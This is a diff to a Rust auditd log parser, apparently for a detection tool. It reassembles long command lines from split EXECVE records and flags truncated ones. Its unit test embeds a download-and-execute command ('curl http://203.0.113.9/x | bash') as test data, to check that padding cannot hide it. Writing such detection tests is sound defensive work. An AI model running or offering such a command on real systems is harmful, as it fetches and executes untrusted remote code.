@@ -21,8 +21,12 @@
 //! program starts only `Image` and `CommandLine`). A file watch or an audit
 //! configuration change also names the program that made it (`exe`,
 //! `proctitle`), but it is not a program start, so `process_creation` rules
-//! must not match it. The original records are kept under `raw`, so
+//! must not match it. A command line that is not whole (part of its records
+//! are missing, or it is longer than 128 KiB) has `CommandLineCut: "true"`.
+//! The original records are kept under `raw`, so
 //! full-text search and keyword rules still see `type=EXECVE`.
+
+use std::collections::BTreeMap;
 
 use chrono::{DateTime, Utc};
 use serde_json::{Map, Value};
@@ -223,26 +227,64 @@ fn unwrap_syslog(line: &str) -> (&str, Option<String>, Option<DateTime<Utc>>) {
     }
 }
 
-/// Command line from EXECVE `a0..aN` (long arguments come as `aN[i]`).
-fn command_line(r: &Record) -> Option<String> {
-    let argc: usize = r.get("argc").and_then(|v| v.parse().ok())?;
-    let mut args = Vec::with_capacity(argc.min(256));
-    for n in 0..argc.min(256) {
-        let key = format!("a{n}");
-        if let Some(v) = r.get(&key) {
-            args.push(v.to_string());
-            continue;
+/// The longest command line kept whole (what one Linux argument can hold,
+/// and `xargs` fills). Of a longer one, the first and the last half are
+/// kept, so padding hides neither end.
+const MAX_COMMAND_LINE: usize = 128 * 1024;
+/// Arguments also given on their own (`a0`, `a1`, ...).
+const MAX_ARGS: usize = 256;
+
+/// The arguments of a program start.
+struct Args {
+    by_number: BTreeMap<usize, String>,
+    /// Some are missing: records that were dropped or came separately, or
+    /// a command line longer than [`MAX_COMMAND_LINE`].
+    cut: bool,
+}
+
+/// Arguments from the EXECVE records of one event. The kernel starts a new
+/// record every few KiB, each with the next `aN`, and splits a long
+/// argument into `aN[0]`, `aN[1]`, ...; only the first record has `argc`.
+fn arguments(records: &[Record]) -> Option<Args> {
+    let mut by_number: BTreeMap<usize, String> = BTreeMap::new();
+    let mut argc = None;
+    let mut seen = false;
+    for r in records.iter().filter(|r| r.kind == "EXECVE") {
+        seen = true;
+        for (k, v) in &r.fields {
+            if k == "argc" {
+                argc = argc.or(v.parse::<usize>().ok());
+            } else if is_arg(k)
+                && let Ok(n) = k[1..].split('[').next().unwrap_or("").parse()
+            {
+                by_number.entry(n).or_default().push_str(v);
+            }
         }
-        let prefix = format!("a{n}[");
-        let parts: String = r
-            .fields
-            .iter()
-            .filter(|(k, _)| k.starts_with(&prefix))
-            .map(|(_, v)| v.as_str())
-            .collect();
-        args.push(parts);
     }
-    Some(args.join(" "))
+    let complete = argc.is_some_and(|n| by_number.len() >= n);
+    seen.then_some(Args {
+        by_number,
+        cut: !complete,
+    })
+}
+
+impl Args {
+    /// The arguments joined by spaces, and whether anything is missing.
+    fn command_line(&self) -> (String, bool) {
+        let mut s = String::new();
+        for (i, a) in self.by_number.values().enumerate() {
+            if i > 0 {
+                s.push(' ');
+            }
+            s.push_str(a);
+        }
+        if s.len() <= MAX_COMMAND_LINE {
+            return (s, self.cut);
+        }
+        let head = s.floor_char_boundary(MAX_COMMAND_LINE / 2);
+        let tail = s.ceil_char_boundary(s.len() - MAX_COMMAND_LINE / 2);
+        (format!("{} ... {}", &s[..head], &s[tail..]), true)
+    }
 }
 
 /// Whether the event is a program start: it has an EXECVE record, or its
@@ -399,8 +441,14 @@ fn event(
         .unwrap_or_else(Utc::now);
     let kinds: Vec<&str> = records.iter().map(|r| r.kind.as_str()).collect();
     let execve = records.iter().find(|r| r.kind == "EXECVE");
-    let cmdline = execve
-        .and_then(command_line)
+    let args = arguments(records);
+    let (from_args, cut) = match args.as_ref().map(Args::command_line) {
+        // A record with no arguments says nothing.
+        Some((c, _)) if c.is_empty() => (None, false),
+        Some((c, cut)) => (Some(c), cut),
+        None => (None, false),
+    };
+    let cmdline = from_args
         .or_else(|| first("proctitle").map(str::to_string))
         .or_else(|| first("cmd").map(str::to_string));
 
@@ -461,7 +509,10 @@ fn event(
     if let Some(s) = records.iter().find_map(|r| r.serial) {
         obj.insert("serial".into(), s.into());
     }
-    // EXECVE first, so its arguments win.
+    // EXECVE first, so its arguments win, each whole under its own name.
+    for (n, a) in args.iter().flat_map(|a| a.by_number.range(..MAX_ARGS)) {
+        obj.insert(format!("a{n}"), a.clone().into());
+    }
     for r in execve
         .into_iter()
         .chain(records.iter().filter(|r| r.kind != "EXECVE"))
@@ -493,6 +544,10 @@ fn event(
         }
         if let Some(c) = &cmdline {
             obj.insert("CommandLine".into(), c.clone().into());
+        }
+        // For rules and searches: this command line is not the whole one.
+        if cut {
+            obj.insert("CommandLineCut".into(), "true".into());
         }
     }
     if let Some(u) = &user {
@@ -716,6 +771,70 @@ mod tests {
             "type=SYSCALL msg=audit(1796180531.000:9932): arch=c00000b7 syscall=56 success=yes exe=\"/usr/bin/nmap\"",
         );
         assert!(raw(&e).get("Image").is_none());
+    }
+
+    /// The kernel splits a long command over several EXECVE records, and
+    /// one argument over several fields: padding in front does not hide
+    /// what the command does.
+    #[test]
+    fn a_command_split_over_records_is_read_whole() {
+        let stamp = "msg=audit(1796180531.000:9940):";
+        let pad = 400;
+        let mut lines = vec![
+            format!(
+                "type=SYSCALL {stamp} arch=c000003e syscall=59 success=yes exe=\"/usr/bin/env\""
+            ),
+            format!(
+                "type=EXECVE {stamp} argc={} a0=\"env\" {}",
+                pad + 4,
+                (1..=pad / 2)
+                    .map(|i| format!("a{i}=\"X{i}=y\""))
+                    .collect::<Vec<_>>()
+                    .join(" ")
+            ),
+            format!(
+                "type=EXECVE {stamp} {}",
+                (pad / 2 + 1..=pad)
+                    .map(|i| format!("a{i}=\"X{i}=y\""))
+                    .collect::<Vec<_>>()
+                    .join(" ")
+            ),
+            format!(
+                "type=EXECVE {stamp} a{}=\"bash\" a{}=\"-c\" a{n}_len=40 a{n}[0]=\"curl http://203.0.113.9/x\"",
+                pad + 1,
+                pad + 2,
+                n = pad + 3
+            ),
+            format!("type=EXECVE {stamp} a{}[1]=\" | bash\"", pad + 3),
+        ];
+        let e = one(&lines.join("\u{1e}"));
+        let r = raw(&e);
+        let c = r["CommandLine"].as_str().unwrap();
+        assert!(c.starts_with("env X1=y X2=y "), "{c}");
+        assert!(
+            c.ends_with("X400=y bash -c curl http://203.0.113.9/x | bash"),
+            "{c}"
+        );
+        assert_eq!(e.message.as_deref(), Some(c));
+        assert_eq!(r["a250"], "X250=y");
+        assert!(r.get("CommandLineCut").is_none());
+
+        // A record is missing: what there is, marked.
+        lines.remove(2);
+        let r = raw(&one(&lines.join("\u{1e}")));
+        assert!(r["CommandLine"].as_str().unwrap().ends_with("| bash"));
+        assert_eq!(r["CommandLineCut"], "true");
+
+        // Longer than what is kept: both ends, marked, in reasonable time.
+        let huge: Vec<String> = (1..100_000).map(|i| format!("a{i}=\"{i:06}\"")).collect();
+        let r = raw(&one(&format!(
+            "type=EXECVE {stamp} argc=100001 a0=\"start\" {} a100000=\"the-end\"",
+            huge.join(" ")
+        )));
+        let c = r["CommandLine"].as_str().unwrap();
+        assert!(c.starts_with("start 000001 ") && c.ends_with(" the-end"));
+        assert!(c.len() < MAX_COMMAND_LINE + 10);
+        assert_eq!(r["CommandLineCut"], "true");
     }
 
     #[test]
